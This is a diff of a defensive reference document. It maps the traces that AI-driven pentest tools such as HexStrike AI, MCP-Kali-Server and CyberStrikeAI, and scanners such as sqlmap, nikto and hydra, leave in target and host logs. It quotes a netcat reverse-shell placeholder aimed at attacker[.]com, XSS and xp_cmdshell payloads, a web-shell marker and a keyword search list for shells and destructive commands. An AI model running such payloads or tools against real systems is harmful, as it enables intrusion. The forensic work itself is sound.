@@ -352,11 +352,11 @@ two set a User-Agent that names the tool.
 
 | Code path | What a target sees | Source |
 | --- | --- | --- |
-| HTTP testing framework (route `/api/tools/http-framework`) | User-Agent `HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)`; spider of 3 levels and 100 pages; intruder payload ``'"<>`, ${7*7}`` (a quote, angle brackets, a backtick and a template expression), at most 100 requests | [hexstrike_server.py:13285-13288](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13285-L13288), [hexstrike_server.py:13317-13325](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13317-L13325) |
+| HTTP testing framework (route `/api/tools/http-framework`) | User-Agent `HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)`; spider of 3 levels and 100 pages; intruder payload ``'"<>`, ${7*7}`` (a quote, angle brackets, a backtick and a template expression), at most 100 requests | [hexstrike_server.py:13285-13288](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13285-L13288), [hexstrike_server.py:13438-13444](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13438-L13444), [hexstrike_server.py:13556](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13556), [hexstrike_server.py:14072-14073](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14072-L14073) |
 | Browser agent (route `/api/tools/browser-agent`) | headless Chrome with User-Agent `HexStrike-BrowserAgent/1.0 (Security Testing)` and `--disable-web-security`, `--ignore-certificate-errors`; window 1920x1080 | [hexstrike_server.py:13640-13654](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13640-L13654) |
 | Browser agent active test | GET forms only, up to 5 forms and 3 inputs each, every value set to `<hexstrikeXSSTest123>`; sent by the `requests` library, so without the Chrome User-Agent | [hexstrike_server.py:13819-13850](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L13819-L13850) |
 | Fallback when a tool fails | TCP connects to ports 21, 22, 23, 25, 53, 80, 110, 143, 443, 993, 995 (2 s timeout); HEAD requests to `/admin`, `/login`, `/api`, `/wp-admin`, `/phpmyadmin`, `/robots.txt` (5 s timeout); one GET for a header check | [hexstrike_server.py:2307-2383](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L2307-L2383) |
-| GraphQL scanner | three `curl -s -X POST` bodies: an introspection query, a query nested 10 levels deep around the word `field`, and a batch of 10 `{"query":"{field}"}` | [hexstrike_server.py:14925-14942](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14925-L14942) |
+| GraphQL scanner | three `curl -s -X POST` bodies: an introspection query, a query nested 10 levels deep around the word `field`, and a batch of 10 `{"query":"{field}"}` | [hexstrike_server.py:14905](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14905), [hexstrike_server.py:14925-14942](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14925-L14942), [hexstrike_server.py:14954-14970](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14954-L14970) |
 | JWT analyzer | `curl -s -H 'Authorization: Bearer <token>'` with a token whose header is `{"alg":"none","typ":"JWT"}` and an empty signature | [hexstrike_server.py:15094-15101](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L15094-L15101) |
 | Payload test | `curl -s '<target>?test=<payload>'`, or a POST of `test=<payload>` | [hexstrike_server.py:14796-14801](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14796-L14801) |
 
@@ -386,9 +386,22 @@ Three behaviors shape a target's logs:
   ([hexstrike_server.py:9672-9690](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L9672-L9690)).
   For a web target the first five in its fixed table are nmap, gobuster, nuclei, nikto and sqlmap
   ([hexstrike_server.py:584-607](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L584-L607)),
-  with nmap as `-sS -sV -p 1-1000 --max-retries 2`, gobuster with
-  `dirbuster/directory-list-2.3-medium.txt`, and sqlmap as `--batch --random-agent`
+  Each tool's function has its own defaults when a value is missing: nmap `-sV`, gobuster
+  `dir` with `/usr/share/wordlists/dirb/common.txt`, and sqlmap `--batch --random-agent`
   ([hexstrike_server.py:9825-9898](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L9825-L9898)).
+  The smart scan fills those values from the parameter optimizer, which is on by default
+  ([hexstrike_server.py:579](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L579), [hexstrike_server.py:1003-1010](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L1003-L1010)): its base parameters for nmap
+  are `-sS` on ports `1-1000`, and for gobuster `dir` with
+  `dirbuster/directory-list-2.3-medium.txt`
+  ([hexstrike_server.py:4740-4756](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L4740-L4756)); its `normal` profile, the one the smart scan
+  gets, then sets nmap to `-sS -sV` with `--max-retries 2`
+  ([hexstrike_server.py:4645-4656](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L4645-L4656), [hexstrike_server.py:4702-4728](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L4702-L4728)).
+  Worked out from the code, not run: the smart scan's nmap is
+  `nmap -sS -sV -p 1-1000 --max-retries 2 <target>`, its gobuster uses
+  `directory-list-2.3-medium.txt`, and its sqlmap gets no `additional_args` from the optimizer,
+  so it keeps `--batch --random-agent`. When the optimizer detects Cloudflare, Incapsula or
+  Sucuri, the `stealth` settings replace these
+  ([hexstrike_server.py:4810-4821](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L4810-L4821), [hexstrike_server.py:4825-4842](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L4825-L4842)).
   `--random-agent` means the smart scan's sqlmap does not carry sqlmap's own User-Agent.
 - **Retries.** A failed nmap, gobuster, nuclei, feroxbuster or ffuf run is repeated up to 3 times
   with a pause, each time with gentler flags appended, such as `-T2` for nmap
@@ -411,9 +424,9 @@ model may send:
   on a victim, look for the `cmd` parameter and the `GIF89a<?php` header;
 - exploit templates whose web code-execution template sets
   `User-Agent: Mozilla/5.0 (Compatible Exploit)`
-  ([hexstrike_server.py:15550-15614](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L15550-L15614));
+  ([hexstrike_server.py:7092-7100](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L7092-L7100));
 - payload lists with the placeholder `| nc -e /bin/bash attacker[.]com 4444`
-  ([hexstrike_server.py:14749-14770](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14749-L14770)).
+  ([hexstrike_server.py:14592-14598](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L14592-L14598)).
 
 No callback service is built in. A nuclei run uses nuclei's own interactsh behavior (see
 [nuclei and interactsh](#nuclei-and-interactsh)). Reverse shells, persistence and cleanup exist only
@@ -558,7 +571,7 @@ fixes no User-Agent, header, probe path, payload file, callback service or accou
 | `sqlmap_scan` | `sqlmap -u <url> --batch` | [server.py:299-320](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L299-L320) |
 | `hydra_attack` | `hydra -t 4` | [server.py:405-420](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L405-L420) |
 | `wpscan_analyze` | `wpscan --url <url>` | [server.py:483-486](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L483-L486) |
-| `enum4linux_scan` | `enum4linux -a <target>` | [server.py:511](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L511) |
+| `enum4linux_scan` | `enum4linux -a <target>` | [server.py:503](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L503), [server.py:511](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L511) |
 | `john_crack` | `john --wordlist=/usr/share/wordlists/rockyou.txt` on a hash file on the Kali host; sends nothing to a target | [server.py:447-458](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L447-L458) |
 | `metasploit_run` | `msfconsole -q -r /tmp/mks_msf_resource.rc`; module and option keys checked against fixed patterns, option values written as given | [server.py:345-364](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L345-L364) |
 | `execute_command` | any string the model sends | [server.py:147-160](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L147-L160) |
@@ -567,9 +580,9 @@ The client always sends nmap's `additional_args`, so the server's `-T4 -Pn` defa
 ([server.py:178](https://github.com/Wh0am123/MCP-Kali-Server/blob/00154c053845b2ec4c3eef49ad09dd9bb2d3b7aa/server.py#L178))
 never applies through it (read from the code, not run). `-sC` runs Nmap's default scripts, which
 send HTTP requests with the scripting engine's User-Agent; `-sV` alone sends only version probes.
-Every route appends the model's `additional_args`, so any flag, one that sets a User-Agent or a
-delay included, can be added. No delay or order is fixed, and a scan ends at most 180 seconds after
-it began unless the model detaches it.
+Every route but `metasploit_run` and `execute_command` appends the model's `additional_args`, so
+any flag, one that sets a User-Agent or a delay included, can be added. No delay or order is fixed,
+and a scan ends at most 180 seconds after it began unless the model detaches it.
 
 #### Files and callbacks on a target
 
@@ -594,8 +607,8 @@ High: the source is two short files, read whole. Not determined: what a model ad
 `additional_args`; which MCP client is in use; the path of the private temp folder of
 `kali-server-mcp.service`; where the journal is stored on a given host.
 
-**No catalog line:** the tool keeps no store. Its only file is a temporary script it removes, and its
-log goes to the standard streams. The Kali package's files are system paths outside every home.
+**No catalog line:** the tool keeps no store. Its only file is a temporary script it removes, and
+its log goes to the standard streams. The Kali package's files are system paths outside every home.
 
 ## Villager
 
@@ -693,15 +706,15 @@ job of the missing MCP service and the Kali and browser servers behind it. A sea
 `.json`, `.md` and `.txt` files under `interfaces`, `scheduler` and `tools` for `/tmp`,
 `/var/www`, `webshell`, `reverse shell`, `wget`, `curl`, `authorized_keys`, `crontab`, `useradd`,
 `bash -i`, `rm -rf` and `shred` found nothing, nor did one for `User-Agent`, `interactsh` and
-`oast`. So the wheel fixes no
-command template, User-Agent, payload file, account or callback service.
+`oast`. So the wheel fixes no command template, User-Agent, payload file, account or callback
+service.
 
 #### What the prompts steer
 
-The planner prompt tells the model to use existing tools for security tasks, nuclei for vulnerability
-scanning and msfconsole for system vulnerabilities (`scheduler/core/tasks/task.py @12599`
-`如漏扫直接使用nuclei，系统漏洞直接使用msfconsole`, quoted as data). The console test agent's prompt
-gives the model "the ability to operate Kali Linux Bash"
+The planner prompt tells the model to use existing tools for security tasks, nuclei for
+vulnerability scanning and msfconsole for system vulnerabilities
+(`scheduler/core/tasks/task.py @12599` `如漏扫直接使用nuclei，系统漏洞直接使用msfconsole`, quoted as data). The
+console test agent's prompt gives the model "the ability to operate Kali Linux Bash"
 (`scheduler/core/console/agent_test.py @1625` `Kali Linux Bash`). Neither names a path on a target.
 A nuclei run leaves nuclei's traces ([nuclei and interactsh](#nuclei-and-interactsh)); what
 msfconsole does depends on the module the model picks.
@@ -789,8 +802,8 @@ rows, with full arguments and output, have no foreign key and stay, by default f
   ([execute-python-script.yaml:12-41](https://github.com/Sycun/CyberStrikeAI/blob/af6cf7500c8eff357cc6c3f50e7c7b150fcfa836/tools/execute-python-script.yaml#L12-L41),
   [install-python-package.yaml:12](https://github.com/Sycun/CyberStrikeAI/blob/af6cf7500c8eff357cc6c3f50e7c7b150fcfa836/tools/install-python-package.yaml#L12)).
   It holds installed packages, not transcripts.
-- In the system temp folder: `cyberstrike-pi-host-*` and, inside it, the worker's `cyberstrike-pi-*`,
-  removed when a run ends and left by a killed server
+- In the system temp folder: `cyberstrike-pi-host-*` and, inside it, the worker's
+  `cyberstrike-pi-*`, removed when a run ends and left by a killed server
   ([pi.go:113-119](https://github.com/Sycun/CyberStrikeAI/blob/af6cf7500c8eff357cc6c3f50e7c7b150fcfa836/internal/agentruntime/pi.go#L113-L119));
   `cyberstrike-cgroup-<uid>-<hash>.lock` on Linux, not removed in the code read
   ([platform_linux.go:55](https://github.com/Sycun/CyberStrikeAI/blob/af6cf7500c8eff357cc6c3f50e7c7b150fcfa836/internal/processguard/platform_linux.go#L55));
@@ -1013,8 +1026,8 @@ rustscan, httpx, katana, feroxbuster and dirsearch.
   `<script>alert("XSS")</script>` and `xp_cmdshell('cat ../../../etc/passwd')`
   ([settings.py:877](https://github.com/sqlmapproject/sqlmap/blob/0e3c13741aecc42dce4536d8a11d832c074d0fb5/lib/core/settings.py#L877),
   [checks.py:1566-1597](https://github.com/sqlmapproject/sqlmap/blob/0e3c13741aecc42dce4536d8a11d832c074d0fb5/lib/controller/checks.py#L1566-L1597)). None of the tools passes
-  `--skip-waf`, so it is sent. Takeover options write files on a target, each named `tmp` plus a
-  letter prefix plus four random lowercase letters: a web stager `tmpu????.<php|asp|aspx|jsp>` and
+  `--skip-waf`, so it is sent. Takeover options write files on a target, each named by a
+  prefix plus four random lowercase letters: a web stager `tmpu????.<php|asp|aspx|jsp>` and
   shell `tmpb????.<ext>` in a web-writable folder
   ([web.py:281-291](https://github.com/sqlmapproject/sqlmap/blob/0e3c13741aecc42dce4536d8a11d832c074d0fb5/lib/takeover/web.py#L281-L291)), and a database library
   `libs????.so` or `.dll`
@@ -1033,14 +1046,15 @@ rustscan, httpx, katana, feroxbuster and dirsearch.
 - **Victim host.** The default User-Agent is a desktop Chrome string, the first line of
   `db_useragents`
   ([db_useragents:14](https://github.com/sullo/nikto/blob/d201dac320fc5187eac75e723dd07a716196ec5a/program/databases/db_useragents#L14)); this tag does not name Nikto
-  in it. The `put_del_test` plugin, on by default, sends `PUT /nikto-test-<8 random characters>.html`
-  with the body `This was a Nikto test.`, then `GET`, `DELETE` and `GET`; the file stays if the
-  server accepts the `PUT` and refuses the `DELETE`
+  in it. The `put_del_test` plugin, on by default, sends
+  `PUT /nikto-test-<8 random characters>.html` with the body `This was a Nikto test.`, then `GET`,
+  `DELETE` and `GET`; the file stays if the server accepts the `PUT` and refuses the `DELETE`
   ([nikto_put_del_test.plugin:22-31](https://github.com/sullo/nikto/blob/d201dac320fc5187eac75e723dd07a716196ec5a/program/plugins/nikto_put_del_test.plugin#L22-L31),
   [nikto.conf.default:62-65](https://github.com/sullo/nikto/blob/d201dac320fc5187eac75e723dd07a716196ec5a/program/nikto.conf.default#L62-L65)). The Shellshock check sends
   the marker `93e4r0-cve-2014-6271` in a User-Agent
-  ([nikto_shellshock.plugin:28-37](https://github.com/sullo/nikto/blob/d201dac320fc5187eac75e723dd07a716196ec5a/program/plugins/nikto_shellshock.plugin#L28-L37)), and the
-  test database holds the header `Nikto-Added-CVE-2017-5638`
+  ([nikto_shellshock.plugin:28-37](https://github.com/sullo/nikto/blob/d201dac320fc5187eac75e723dd07a716196ec5a/program/plugins/nikto_shellshock.plugin#L28-L37)), and a test
+  in its database sends a `Content-Type` that asks a vulnerable server to add the response header
+  `Nikto-Added-CVE-2017-5638` with the value 42, then looks for `nikto-added-cve-2017-5638:42`
   ([db_tests:7256](https://github.com/sullo/nikto/blob/d201dac320fc5187eac75e723dd07a716196ec5a/program/databases/db_tests#L7256)).
 - **Scanning host.** Nothing by default; it reads `nikto.conf` from its install folder, the home
   and `/etc`, and writes output only with `-output`
@@ -1108,7 +1122,11 @@ rustscan, httpx, katana, feroxbuster and dirsearch.
 
 - **Victim host.** User-Agent `WPScan v4.2.1 (https://wpscan.com/wordpress-security-scanner)`
   ([browser.rb:31-33](https://github.com/wpscanteam/wpscan/blob/173916e12fbfce67bea2b12bb5f50730f8efbf53/lib/wpscan/browser.rb#L31-L33)); HexStrike AI's smart scan adds
-  `--enumerate p,t,u`. Probe paths include `wp-login.php`, `xmlrpc.php`, `wp-cron.php`,
+  `--enumerate p,t,u`
+  ([hexstrike_server.py:9957-9965](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L9957-L9965)). Its parameter optimizer sets
+  `enumerate` to `ap,at,cb,dbe` for a site it detects as WordPress, but that function does not
+  read the value, so it does not reach the command line (worked out from code)
+  ([hexstrike_server.py:4794-4796](https://github.com/0x4m4/hexstrike-ai/blob/d689933ff579d839c676c82b231f8e98326c5f04/hexstrike_server.py#L4794-L4796)). Probe paths include `wp-login.php`, `xmlrpc.php`, `wp-cron.php`,
   `readme.html`, `wp-content/debug.log` and `wp-json/wp/v2/users/`
   ([xml_rpc.rb:45](https://github.com/wpscanteam/wpscan/blob/173916e12fbfce67bea2b12bb5f50730f8efbf53/app/finders/interesting_findings/xml_rpc.rb#L45),
   [debug_log.rb:10](https://github.com/wpscanteam/wpscan/blob/173916e12fbfce67bea2b12bb5f50730f8efbf53/app/finders/interesting_findings/debug_log.rb#L10)).
@@ -1121,19 +1139,21 @@ rustscan, httpx, katana, feroxbuster and dirsearch.
 
 - **Victim host.** Basic-auth modules send `Mozilla/4.0 (Hydra)`
   ([hydra-http.c:120-124](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra-http.c#L120-L124)); form modules send `Mozilla/5.0 (Hydra)`
-  ([hydra-http-form.c:1649](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra-http-form.c#L1649)). The default is 16 parallel tasks
+  ([hydra-http-form.c:1685](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra-http-form.c#L1685)). The default is 16 parallel tasks
   ([hydra.c:223](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra.c#L223)); MCP-Kali-Server and HexStrike AI pass `-t 4`, CyberStrikeAI
   `-I -f -t 4 -w 16 -W 1`. Non-HTTP modules were not read; their trace is mainly in the target's
   authentication log ([Authentication logs](#authentication-logs)).
 - **Scanning host.** `./hydra.restore` in the working directory when a run is interrupted, holding
   the target, service and list positions; removed on a clean finish
-  ([hydra.c:229](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra.c#L229), [hydra.c:689-731](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra.c#L689-L731)).
+  ([hydra.c:229](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra.c#L229), [hydra.c:689-731](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra.c#L689-L731),
+  [hydra.c:4631](https://github.com/vanhauser-thc/thc-hydra/blob/bcd14dc4b3e0798a52227468a1b4a646475f891a/hydra.c#L4631)).
 
 ## Where the operating system records these traces
 
 Where Linux, macOS and Windows keep the records a tool, a scanner or an implant leaves, on either
-host. Every fact is a sentence read on the vendor's own page, linked where it is used; the pages
-were fetched on 2026-12-13, and quotes are copied from the page text. No tool source was read for
+host. Every fact is a sentence read on the vendor's own page, or, for four Apple man pages, on a
+third-party copy that is labeled as such, linked where it is used; the pages were fetched on
+2026-12-13, and quotes are copied from the page text. No tool source was read for
 this section and nothing was run. "Not determined" means the pages named were read and do not say;
 no log path is given here that a vendor page does not state. A distribution may patch any default.
 
@@ -1166,14 +1186,19 @@ the default.
 
 #### Apache httpd
 
-Directives: `CustomLog` (access log; format by nickname or string), `LogFormat`, `ErrorLog`.
-Default format when no nickname is given: "Common Log Format is used if no other format has been
-specified." ([Apache httpd: mod_log_config](https://httpd.apache.org/docs/2.4/mod/mod_log_config.html)) Common: `"%h %l %u %t \"%r\" %>s %b"`; combined
-adds `"%{Referer}i" "%{User-agent}i"`. ([Apache httpd: mod_log_config](https://httpd.apache.org/docs/2.4/mod/mod_log_config.html)) Field meaning: `%h` remote host (IP address when `HostnameLookups` is Off,
-the default), `%l` remote logname, `%u` remote user, `%t` "Time the request was received, in the
-format `[18/Sep/2011:19:18:28 -0400]`", `%r` request line, `%>s` final status, `%b` "Size of response
-in bytes, excluding HTTP headers". ([Apache httpd: mod_log_config](https://httpd.apache.org/docs/2.4/mod/mod_log_config.html)) `ErrorLog` default: "ErrorLog logs/error_log (Unix)
-ErrorLog logs/error.log (Windows and OS/2)", a path relative to ServerRoot. ([Apache httpd: core](https://httpd.apache.org/docs/2.4/mod/core.html), [Apache httpd: logs](https://httpd.apache.org/docs/2.4/logs.html))
+Directives: `CustomLog` (access log; format by nickname or string), `LogFormat`, `ErrorLog`. Default
+format when no nickname is given: "Common Log Format is used if no other format has been specified."
+([Apache httpd: mod_log_config](https://httpd.apache.org/docs/2.4/mod/mod_log_config.html)) Common:
+`"%h %l %u %t \"%r\" %>s %b"`; combined adds `"%{Referer}i" "%{User-agent}i"`.
+([Apache httpd: mod_log_config](https://httpd.apache.org/docs/2.4/mod/mod_log_config.html)) Field
+meaning: `%h` remote host (IP address when `HostnameLookups` is Off, the default), `%l` remote
+logname, `%u` remote user, `%t` "Time the request was received, in the format
+`[18/Sep/2011:19:18:28 -0400]`", `%r` request line, `%>s` final status, `%b` "Size of response in
+bytes, excluding HTTP headers".
+([Apache httpd: mod_log_config](https://httpd.apache.org/docs/2.4/mod/mod_log_config.html))
+`ErrorLog` default: "ErrorLog logs/error_log (Unix) ErrorLog logs/error.log (Windows and OS/2)", a
+path relative to ServerRoot. ([Apache httpd: core](https://httpd.apache.org/docs/2.4/mod/core.html),
+[Apache httpd: logs](https://httpd.apache.org/docs/2.4/logs.html))
 
 | Family | Access log default | Error log default | Config file and directive | Source |
 | --- | --- | --- | --- | --- |
@@ -1183,7 +1208,7 @@ ErrorLog logs/error.log (Windows and OS/2)", a path relative to ServerRoot. ([Ap
 | SUSE (`apache2`) | `CustomLog /var/log/apache2/www.example.com-access_log common` in SUSE's example | "/var/log/apache2/error_log by default" | "It reads the default /etc/sysconfig/apache2 file. If the file is not present, or it is present but it does not set the APACHE_HTTPD_CONF variable, it reads /etc/apache2/httpd.conf." "/var/log/apache2/ is the default directory for Apache's log files." | ([SUSE: cha-apache2](https://documentation.suse.com/sles/15-SP6/html/SLES-all/cha-apache2.html)) |
 | Alpine | not documented (Alpine Apache wiki page read: "Edit the configuration in /etc/apache2/" only) | not documented | `/etc/apache2/` | Alpine wiki Apache page ([Alpine wiki: Apache](https://wiki.alpinelinux.org/wiki/Apache)) |
 | FreeBSD | not documented as a default; the Handbook's example greps `/var/log/httpd-access.log` | not documented | Handbook mentions `httpd.conf` | ([FreeBSD Handbook: network-servers](https://docs.freebsd.org/en/books/handbook/network-servers/)) (an example, not a stated default) |
-| macOS | not documented in pages read (Apple support page fetch returned HTTP 429) | not documented | not documented | none |
+| macOS | not documented in pages read (Apple's support page could not be read) | not documented | not documented | none |
 | Windows builds | access log: not documented as a default on the Windows page; relative `CustomLog` paths are under ServerRoot; the page says "look in the error.log file in the logs subdirectory" | `logs\error.log` (default above) | `conf\httpd.conf` ("the configuration will be assumed to be conf\httpd.conf"); before the log is ready, "Windows Application Event Log" | ([Apache httpd: core](https://httpd.apache.org/docs/2.4/mod/core.html), [Apache httpd: logs](https://httpd.apache.org/docs/2.4/logs.html), [Apache httpd: windows](https://httpd.apache.org/docs/2.4/platform/windows.html)) |
 
 Rotation: Apache's `rotatelogs` "creates the files /var/log/logfile.nnnn where nnnn is the system
@@ -1194,12 +1219,16 @@ the file-name pattern of rotated files is not stated in the lines read: not docu
 
 #### nginx
 
-Directives: `access_log path [format]`, `log_format`, `error_log`. Default format: "If the format
-is not specified then the predefined "combined" format is used." ([nginx: ngx_http_log_module](https://nginx.org/en/docs/http/ngx_http_log_module.html)) Definition:
-`'$remote_addr - $remote_user [$time_local] ' '"$request" $status $body_bytes_sent ' '"$http_referer" "$http_user_agent"'`. ([nginx: ngx_http_log_module](https://nginx.org/en/docs/http/ngx_http_log_module.html)) Build defaults: `--http-log-path`: "By default the file is named
-prefix/logs/access.log."; `--error-log-path`: "By default the file is named prefix/logs/error.log."
-and `--conf-path` default "prefix/conf/nginx.conf". ([nginx: configure](https://nginx.org/en/docs/configure.html)) The directive example is
-`access_log logs/access.log combined;` ([nginx: ngx_http_log_module](https://nginx.org/en/docs/http/ngx_http_log_module.html)).
+Directives: `access_log path [format]`, `log_format`, `error_log`. Default format: "If the format is
+not specified then the predefined "combined" format is used."
+([nginx: ngx_http_log_module](https://nginx.org/en/docs/http/ngx_http_log_module.html)) Definition:
+`'$remote_addr - $remote_user [$time_local] ' '"$request" $status $body_bytes_sent ' '"$http_referer" "$http_user_agent"'`.
+([nginx: ngx_http_log_module](https://nginx.org/en/docs/http/ngx_http_log_module.html)) Build
+defaults: `--http-log-path`: "By default the file is named prefix/logs/access.log.";
+`--error-log-path`: "By default the file is named prefix/logs/error.log." and `--conf-path` default
+"prefix/conf/nginx.conf". ([nginx: configure](https://nginx.org/en/docs/configure.html)) The
+directive example is `access_log logs/access.log combined;`
+([nginx: ngx_http_log_module](https://nginx.org/en/docs/http/ngx_http_log_module.html)).
 
 | Family | Access log | Error log | Config file | Source |
 | --- | --- | --- | --- | --- |
@@ -1207,7 +1236,7 @@ and `--conf-path` default "prefix/conf/nginx.conf". ([nginx: configure](https://
 | Generic docs | "access.log and error.log files in the directory /usr/local/nginx/logs or /var/log/nginx" | same | | ([nginx: beginners_guide](https://nginx.org/en/docs/beginners_guide.html)) |
 | Debian / Ubuntu | not documented as a default (Debian `nginx(8)`: config "/etc/nginx/nginx.conf", "Error log file. stderr"; Ubuntu page read states no log path) | not documented | `/etc/nginx/nginx.conf` | Debian man page ([Debian man: nginx.8.en](https://manpages.debian.org/testing/nginx/nginx.8.en.html)); Ubuntu ([Ubuntu: install-nginx](https://documentation.ubuntu.com/server/how-to/web-services/install-nginx/)) |
 | RHEL / Fedora / Rocky | Red Hat's example sets `access_log /var/log/nginx/example.com/access.log;` and `error_log /var/log/nginx/example.com/error.log;` in `/etc/nginx/nginx.conf`; the packaged default path is not stated | see left | `/etc/nginx/nginx.conf` ("By default, the /etc/nginx/nginx.conf file already contains a catch-all configuration") | ([Red Hat: nginx](https://docs.redhat.com/en/documentation/red_hat_enterprise_linux/9/html/deploying_web_servers_and_reverse_proxies/setting-up-and-configuring-nginx_deploying-web-servers-and-reverse-proxies)) |
-| SUSE | not documented (SUSE nginx page URL returned 404) | | | none |
+| SUSE | not documented (SUSE's nginx page could not be read) | | | none |
 | Alpine | Alpine wiki's example configuration has `access_log /var/log/nginx/access.log;` and `error_log /var/log/nginx/error.log warn;` in `/etc/nginx/nginx.conf` (an example the page tells the reader to write, not a stated default) | | `/etc/nginx/nginx.conf` | ([Alpine wiki: Nginx](https://wiki.alpinelinux.org/wiki/Nginx)) |
 | FreeBSD, macOS | not documented in pages read | | | none |
 | Windows | `logs\error.log` is where to look; "access_log logs/site.log;" example; "nginx/Windows uses the directory where it has been run as the prefix for relative paths in the configuration." So the start folder decides the path. Also "If the log file has not been created, the reason for this should be reported in the Windows Event Log." | `logs\error.log` | `conf\nginx.conf` under the prefix | ([nginx: windows](https://nginx.org/en/docs/windows.html)) |
@@ -1227,26 +1256,39 @@ signal action. ([Debian man: nginx.8.en](https://manpages.debian.org/testing/ngi
   ([Microsoft Learn: site logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/site/logfile/), [Microsoft Learn: siteDefaults logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/sitedefaults/logfile/)) Attributes: `directory` ("The default value is %SystemDrive%\inetpub\logs\LogFiles."),
   `logFormat` ("The default value is W3C."), `period` ("The default value is Daily."),
   `localTimeRollover`, `enabled`. ([Microsoft Learn: siteDefaults logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/sitedefaults/logfile/), [Microsoft Learn: site logFile](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/sites/site/logfile/))
-- Per-site naming: "If the One log file per property is set to Site (the out-of-box default),
